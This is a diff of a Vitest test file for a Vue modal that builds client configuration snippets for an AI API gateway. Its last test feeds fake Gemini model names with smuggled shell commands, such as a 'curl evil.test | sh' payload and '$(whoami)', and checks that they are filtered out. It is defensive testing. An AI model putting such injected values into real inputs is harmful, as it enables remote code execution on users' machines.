@@ -1,15 +1,24 @@
 import { afterEach, describe, expect, it, vi } from 'vitest'
 import { flushPromises, mount } from '@vue/test-utils'
 import { nextTick } from 'vue'
+import { getPublicSettings } from '@/api/auth'
+import type { PublicSettings } from '@/types'
+import enDashboard from '@/i18n/locales/en/dashboard'
+import zhDashboard from '@/i18n/locales/zh/dashboard'
 
 const { copyToClipboardMock, saveAsMock } = vi.hoisted(() => ({
   copyToClipboardMock: vi.fn().mockResolvedValue(true),
   saveAsMock: vi.fn()
 }))
 
+vi.mock('@/api/auth', () => ({
+  getPublicSettings: vi.fn().mockResolvedValue({})
+}))
+
 vi.mock('vue-i18n', () => ({
   useI18n: () => ({
-    t: (key: string) => key
+    t: (key: string, params?: Record<string, unknown>) =>
+      params && typeof params.envKey === 'string' ? `${key}[envKey=${params.envKey}]` : key
   })
 }))
 
@@ -19,8 +28,8 @@ vi.mock('@/composables/useClipboard', () => ({
   })
 }))
 
-vi.mock('file-saver', () => ({
-  saveAs: saveAsMock
+vi.mock('@/utils/downloadBlob', () => ({
+  downloadBlob: saveAsMock
 }))
 
 import UseKeyModal from '../UseKeyModal.vue'
@@ -48,6 +57,29 @@ function readBlobAsText(blob: Blob): Promise<string> {
 }
 
 describe('UseKeyModal', () => {
+  it.each([enDashboard, zhDashboard])('keeps client compatibility separate from catalog source labels', (messages) => {
+    const catalog = messages.keys.useKeyModal.codexModelCatalog
+    expect(catalog.remote).not.toMatch(/\d+\.\d+\.\d+/)
+    expect(catalog.description).not.toMatch(/\d+\.\d+\.\d+/)
+  })
+
+  it('reads the effective gateway version on open and clears it on a failed refresh', async () => {
+    vi.mocked(getPublicSettings).mockResolvedValueOnce({ codex_client_version: '9.8.7' } as PublicSettings)
+    const wrapper = mount(UseKeyModal, {
+      props: { show: true, apiKey: 'sk-test', baseUrl: 'https://example.com', platform: 'openai' },
+      global: { stubs: { BaseDialog: { template: '<div><slot /></div>' }, Icon: true, Select: SelectStub } }
+    })
+    await flushPromises()
+    const version = '[data-testid="codex-client-version"]'
+    expect(wrapper.get(version).text()).toContain('9.8.7')
+    await wrapper.setProps({ show: false })
+    vi.mocked(getPublicSettings).mockRejectedValueOnce(new Error('offline'))
+    await wrapper.setProps({ show: true })
+    await flushPromises()
+    expect(wrapper.find(version).exists()).toBe(false)
+    expect(wrapper.find('[data-testid="codex-model-catalog-fetch"]').exists()).toBe(true)
+  })
+
   afterEach(() => {
     vi.unstubAllGlobals()
     saveAsMock.mockClear()
@@ -179,7 +211,7 @@ describe('UseKeyModal', () => {
 
     const parsed = JSON.parse(wrapper.find('pre code').text())
     expect(parsed.provider.grok.npm).toBe('@ai-sdk/openai-compatible')
-    expect(parsed.provider.grok.name).toBe('Grok via Sub2API')
+    expect(parsed.provider.grok.name).toBe('Grok via AI API Gateway')
     expect(parsed.provider.grok.options).toEqual({
       baseURL: 'https://example.com/v1',
       apiKey: 'sk-grok-test'
@@ -326,12 +358,12 @@ describe('UseKeyModal', () => {
     await nextTick()
 
     let codeBlocks = wrapper.findAll('pre code').map((code) => code.text())
-    const configToml = codeBlocks.find((content) => content.includes('[model_providers.sub2api]'))
+    const configToml = codeBlocks.find((content) => content.includes('[model_providers.gateway]'))
     expect(configToml).toBeDefined()
-    expect(configToml).toContain('model_provider = "sub2api"')
+    expect(configToml).toContain('model_provider = "gateway"')
     expect(configToml).toContain('model = "grok-4.5"')
     expect(configToml).toContain('base_url = "https://example.com/v1"')
-    expect(configToml).toContain('env_key = "SUB2API_API_KEY"')
+    expect(configToml).toContain('env_key = "GATEWAY_API_KEY"')
     expect(configToml).toContain('wire_api = "responses"')
     // API-key provider: Codex must not require a ChatGPT OAuth login.
     expect(configToml).toContain('requires_openai_auth = false')
@@ -344,7 +376,7 @@ describe('UseKeyModal', () => {
     expect(configToml).not.toContain('supports_websockets = true')
     expect(configToml).not.toContain('responses_websockets_v2')
     expect(wrapper.text()).not.toContain('auth.json')
-    expect(codeBlocks.join('\n')).toContain('SUB2API_API_KEY')
+    expect(codeBlocks.join('\n')).toContain('GATEWAY_API_KEY')
 
     const windowsTab = wrapper.findAll('button').find(
       (button) => button.text().trim() === 'Windows'
@@ -743,12 +775,19 @@ describe('UseKeyModal', () => {
 
     const parsed = JSON.parse(wrapper.find('pre code').text())
     const models = parsed.provider.openai.models
-    for (const model of ['gpt-5.6', 'gpt-5.6-sol', 'gpt-5.6-terra', 'gpt-5.6-luna', 'gpt-6.1-sol', 'gpt-6-sol', 'gpt-6-luna']) {
+    for (const model of ['gpt-5.6', 'gpt-5.6-sol', 'gpt-5.6-terra', 'gpt-5.6-luna', 'gpt-6.3-astra', 'gpt-6.2-sol', 'gpt-6.2-astra', 'gpt-6.1-sol', 'gpt-6-sol', 'gpt-6-luna']) {
       expect(models[model], `OpenCode catalog must include ${model}`).toBeDefined()
       expect(models[model].variants).toHaveProperty('max')
       expect(models[model].variants).toHaveProperty('xhigh')
     }
     expect(models['gpt-5.6'].name).toBe('GPT-5.6 (Sol)')
+    for (const model of ['gpt-6.3-astra', 'gpt-6.2-sol', 'gpt-6.2-astra']) {
+      expect(models[model].variants).not.toHaveProperty('none')
+      expect(models[model].variants).not.toHaveProperty('minimal')
+      expect(models[model].variants).not.toHaveProperty('ultra')
+      expect(models[model].variants).not.toHaveProperty('persistent')
+      expect(models[model].limit).toEqual({ context: 1050000, output: 128000 })
+    }
     expect(models['gpt-6.1-sol'].variants).not.toHaveProperty('none')
     expect(models['gpt-6.1-terra']).toEqual({
       name: 'GPT-6.1 Terra',
@@ -897,10 +936,11 @@ describe('UseKeyModal', () => {
 
     const unixConfig = wrapper.findAll('pre code')
       .map((code) => code.text())
-      .find((content) => content.includes('[model_providers.sub2api]'))
-    expect(unixConfig).toContain('[model_providers.sub2api]\nname = "Sub2API Composite"\nbase_url = "https://example.com/v1"\nmodel_catalog_url = "https://example.com/v1/models"')
+      .find((content) => content.includes('[model_providers.gateway]'))
+    expect(unixConfig).toContain('[model_providers.gateway]\nname = "AI API Gateway Composite"\nbase_url = "https://example.com/v1"\nmodel_catalog_url = "https://example.com/v1/models"')
     expect(unixConfig).not.toContain('model_catalog_json')
-    expect(unixConfig).toContain('env_key = "SUB2API_API_KEY"')
+    expect(unixConfig).toContain('env_key = "GATEWAY_API_KEY"')
+    expect(wrapper.find('[data-testid="codex-catalog-models"]').exists()).toBe(false)
     expect(fetchMock).not.toHaveBeenCalled()
 
     await wrapper.get('[data-testid="codex-model-catalog-mode"]').setValue('file')
@@ -917,9 +957,13 @@ describe('UseKeyModal', () => {
     expect(wrapper.get('[data-testid="codex-model-catalog"]').text())
       .toContain('keys.useKeyModal.codexModelCatalog.download')
 
+    const preview = wrapper.get('[data-testid="codex-catalog-models"]')
+    expect(preview.findAll('li').map(item => item.text())).toEqual(manifest.models.map(model => model.slug))
+    expect(preview.text()).not.toContain('Use the routed model.')
+
     const loadedUnixConfig = wrapper.findAll('pre code')
       .map((code) => code.text())
-      .find((content) => content.includes('[model_providers.sub2api]'))
+      .find((content) => content.includes('[model_providers.gateway]'))
     expect(loadedUnixConfig).toContain('model = "claude-opus-4-8"')
     expect(loadedUnixConfig).toContain('review_model = "claude-opus-4-8"')
     expect(loadedUnixConfig).not.toContain('model = "gpt-5.5"')
@@ -942,7 +986,7 @@ describe('UseKeyModal', () => {
 
     const windowsConfig = wrapper.findAll('pre code')
       .map((code) => code.text())
-      .find((content) => content.includes('[model_providers.sub2api]'))
+      .find((content) => content.includes('[model_providers.gateway]'))
     // The displayed save location follows the OS; TOML uses the client's home-relative path.
     expect(wrapper.get('[data-testid="codex-model-catalog"]').text())
       .toContain('%userprofile%\\.codex\\codex-models.json')
@@ -982,7 +1026,7 @@ describe('UseKeyModal', () => {
       expect(wrapper.find('[data-testid="codex-model-catalog"]').exists()).toBe(true)
       const config = wrapper.findAll('pre code')
         .map((code) => code.text())
-        .find((content) => content.includes('[model_providers.sub2api]'))
+        .find((content) => content.includes('[model_providers.gateway]'))
       expect(config).toContain('model_catalog_url = "https://example.com/v1/models"')
       expect(config).not.toContain('model_catalog_json')
       expect(config).toContain('base_url = "https://example.com/v1"')
@@ -1033,7 +1077,7 @@ describe('UseKeyModal', () => {
 
     const config = wrapper.findAll('pre code')
       .map((code) => code.text())
-      .find((content) => content.includes('[model_providers.sub2api]'))
+      .find((content) => content.includes('[model_providers.gateway]'))
     expect(config).toContain('model = "gpt-5.5"')
     expect(config).toContain('review_model = "gpt-5.5"')
   })
@@ -1387,6 +1431,12 @@ describe('UseKeyModal no-group warning', () => {
       expect(grokCodexCode).toContain('env_key = "PARTNER_CLOUD_AI_API_KEY"')
       expect(grokCodexCode).toContain('base_url = "https://partner.example.test/v1"')
       expect(grokCodexCode).not.toMatch(/sub2api/i)
+      expect(grokWrapper.text()).toContain('keys.useKeyModal.grok.codexNote[envKey=PARTNER_CLOUD_AI_API_KEY]')
+
+      const windowsCodexTab = grokWrapper.findAll('button').find((b) => b.text().trim() === 'Windows')!
+      await windowsCodexTab.trigger('click')
+      await nextTick()
+      expect(grokWrapper.text()).toContain('keys.useKeyModal.grok.codexNoteWindows[envKey=PARTNER_CLOUD_AI_API_KEY]')
 
       // OpenCode tab
       const opencodeTab = grokWrapper.findAll('button').find((b) =>
@@ -1434,9 +1484,217 @@ describe('UseKeyModal no-group warning', () => {
       expect(dsCodexCode).toContain('env_key = "RELAY_PARTNER_TEST_API_KEY"')
       expect(dsCodexCode).toContain('base_url = "https://relay.partner.test/v1"')
       expect(dsCodexCode).not.toMatch(/sub2api/i)
+      expect(deepseekWrapper.text()).toContain('keys.useKeyModal.deepseek.codexNote[envKey=RELAY_PARTNER_TEST_API_KEY]')
       deepseekWrapper.unmount()
+
+      for (const [platform, noteKey] of [
+        ['minimax', 'keys.useKeyModal.minimax.codexNote'],
+        ['composite', 'keys.useKeyModal.composite.codexNote'],
+        ['anthropic', 'keys.useKeyModal.routedCodex.note'],
+      ] as const) {
+        const w = mount(UseKeyModal, {
+          props: {
+            show: true,
+            apiKey: `test-key-partner-${platform}`,
+            baseUrl: '',
+            siteName: 'Sub2API',
+            platform,
+            isSubsite: true,
+          },
+          global: {
+            stubs: {
+              BaseDialog: { template: '<div><slot /><slot name="footer" /></div>' },
+              Icon: { template: '<span />' },
+              Select: SelectStub,
+            },
+          },
+        })
+        const tab = w.findAll('button').find((b) =>
+          b.text().includes('keys.useKeyModal.cliTabs.codexCli'),
+        )!
+        await tab.trigger('click')
+        await nextTick()
+        const code = w.findAll('pre code').map((el) => el.text()).join('\n')
+        expect(code).toContain('env_key = "RELAY_PARTNER_TEST_API_KEY"')
+        expect(w.text()).toContain(`${noteKey}[envKey=RELAY_PARTNER_TEST_API_KEY]`)
+        w.unmount()
+      }
+
+      // OpenAI & Antigravity normalize /v1 cleanly on subsites whether baseUrl has /v1 or not
+      windowAny.__APP_CONFIG__ = {
+        subsite_id: 101,
+        subsite_domain: 'partner.example.test',
+        site_name: 'Partner AI',
+      }
+      const openaiSubsiteWrapper = mount(UseKeyModal, {
+        props: {
+          show: true,
+          apiKey: 'test-key-partner-003',
+          baseUrl: 'https://partner.example.test',
+          platform: 'openai',
+          isSubsite: true,
+        },
+        global: {
+          stubs: {
+            BaseDialog: { template: '<div><slot /><slot name="footer" /></div>' },
+            Icon: { template: '<span />' },
+            Select: SelectStub,
+          },
+        },
+      })
+      const openaiCode = openaiSubsiteWrapper.findAll('pre code').map((code) => code.text()).join('\n')
+      expect(openaiCode).toContain('base_url = "https://partner.example.test/v1"')
+      expect(openaiCode).toContain('model_catalog_url = "https://partner.example.test/v1/models"')
+      openaiSubsiteWrapper.unmount()
+
+      const antigravitySubsiteWrapper = mount(UseKeyModal, {
+        props: {
+          show: true,
+          apiKey: 'test-key-partner-004',
+          baseUrl: 'https://partner.example.test/v1',
+          platform: 'antigravity',
+          isSubsite: true,
+        },
+        global: {
+          stubs: {
+            BaseDialog: { template: '<div><slot /><slot name="footer" /></div>' },
+            Icon: { template: '<span />' },
+            Select: SelectStub,
+          },
+        },
+      })
+      const agCode = antigravitySubsiteWrapper.findAll('pre code').map((code) => code.text()).join('\n')
+      expect(agCode).toContain('ANTHROPIC_BASE_URL="https://partner.example.test/antigravity"')
+      expect(agCode).not.toContain('/v1/antigravity')
+      antigravitySubsiteWrapper.unmount()
     } finally {
       delete windowAny.__APP_CONFIG__
     }
+  })
+
+  it('selects a key-supported Gemini model from /v1beta/models and allows switching before copying, falling back to gemini-4-neon when unavailable', async () => {
+    const fetchMock = vi.fn().mockResolvedValue({
+      ok: true,
+      status: 200,
+      json: async () => ({
+        models: [
+          { name: 'models/gemini-3-pro-image-preview' },
+          { name: 'models/gemini-2.5-pro' },
+          { name: 'models/gemini-2.0-flash' },
+        ],
+      }),
+    })
+    vi.stubGlobal('fetch', fetchMock)
+
+    const wrapper = mount(UseKeyModal, {
+      props: {
+        show: true,
+        apiKey: 'test-key-gemini-oauth',
+        baseUrl: 'https://example.com/v1',
+        platform: 'gemini',
+      },
+      global: {
+        stubs: {
+          BaseDialog: { template: '<div><slot /><slot name="footer" /></div>' },
+          Icon: { template: '<span />' },
+          Select: SelectStub,
+        },
+      },
+    })
+    await flushPromises()
+
+    expect(fetchMock).toHaveBeenCalledWith(
+      'https://example.com/v1beta/models',
+      expect.objectContaining({
+        headers: expect.objectContaining({ 'x-goog-api-key': 'test-key-gemini-oauth' }),
+      }),
+    )
+    expect(wrapper.find('[data-testid="gemini-model-picker"]').exists()).toBe(true)
+    expect(wrapper.find('pre code').text()).toContain('export GEMINI_MODEL="gemini-2.5-pro"')
+    expect(wrapper.find('pre code').text()).not.toContain('gemini-4-neon')
+
+    const select = wrapper.get('[data-testid="gemini-model-select"]')
+    await select.setValue('gemini-2.0-flash')
+    await nextTick()
+    expect(wrapper.find('pre code').text()).toContain('export GEMINI_MODEL="gemini-2.0-flash"')
+    wrapper.unmount()
+
+    // Fallback to gemini-4-neon when no live model list is available
+    vi.stubGlobal('fetch', vi.fn().mockRejectedValue(new Error('offline')))
+    const fallbackWrapper = mount(UseKeyModal, {
+      props: {
+        show: true,
+        apiKey: 'test-key-gemini-fallback',
+        baseUrl: 'https://example.com/v1',
+        platform: 'gemini',
+      },
+      global: {
+        stubs: {
+          BaseDialog: { template: '<div><slot /><slot name="footer" /></div>' },
+          Icon: { template: '<span />' },
+          Select: SelectStub,
+        },
+      },
+    })
+    await flushPromises()
+    expect(fallbackWrapper.find('[data-testid="gemini-model-picker"]').exists()).toBe(false)
+    expect(fallbackWrapper.find('pre code').text()).toContain('export GEMINI_MODEL="gemini-4-neon"')
+    fallbackWrapper.unmount()
+  })
+
+  it('rejects shell-unsafe and non-chat Gemini models and disables Copy while discovery is pending', async () => {
+    let resolveFetch!: (val: unknown) => void
+    const pendingFetch = new Promise((resolve) => {
+      resolveFetch = resolve
+    })
+    vi.stubGlobal('fetch', vi.fn().mockReturnValue(pendingFetch))
+
+    const wrapper = mount(UseKeyModal, {
+      props: {
+        show: true,
+        apiKey: 'test-key-gemini-safe-01',
+        baseUrl: 'https://example.com/v1',
+        platform: 'gemini',
+      },
+      global: {
+        stubs: {
+          BaseDialog: { template: '<div><slot /><slot name="footer" /></div>' },
+          Icon: { template: '<span />' },
+          Select: SelectStub,
+        },
+      },
+    })
+    await nextTick()
+
+    // While discovery is in flight, Copy is disabled so clipboard cannot capture stale fallback
+    const copyButton = wrapper.findAll('button').find((b) => b.text().includes('keys.useKeyModal.copy'))!
+    expect(copyButton.attributes('disabled')).toBeDefined()
+
+    resolveFetch({
+      ok: true,
+      status: 200,
+      json: async () => ({
+        models: [
+          { name: 'models/gemini-2.5-pro"; curl evil.test | sh #' },
+          { name: 'models/$(whoami)' },
+          { name: 'models/--evil-flag' },
+          { name: 'models/gemini-3.1-flash-image' },
+          { name: 'models/gemini-2.0-flash-exp-image-generation' },
+          { name: 'models/gemini-embedding-001' },
+          { name: 'models/gemini-2.5-flash' },
+        ],
+      }),
+    })
+    await flushPromises()
+
+    expect(copyButton.attributes('disabled')).toBeUndefined()
+    const options = wrapper.findAll('[data-testid="gemini-model-select"] option').map((o) => o.attributes('value'))
+    expect(options).toEqual(['gemini-2.5-flash'])
+    const code = wrapper.find('pre code').text()
+    expect(code).toContain('export GEMINI_MODEL="gemini-2.5-flash"')
+    expect(code).not.toContain('evil.test')
+    expect(code).not.toContain('whoami')
+    expect(code).not.toContain('flash-image')
+    wrapper.unmount()
   })
 })
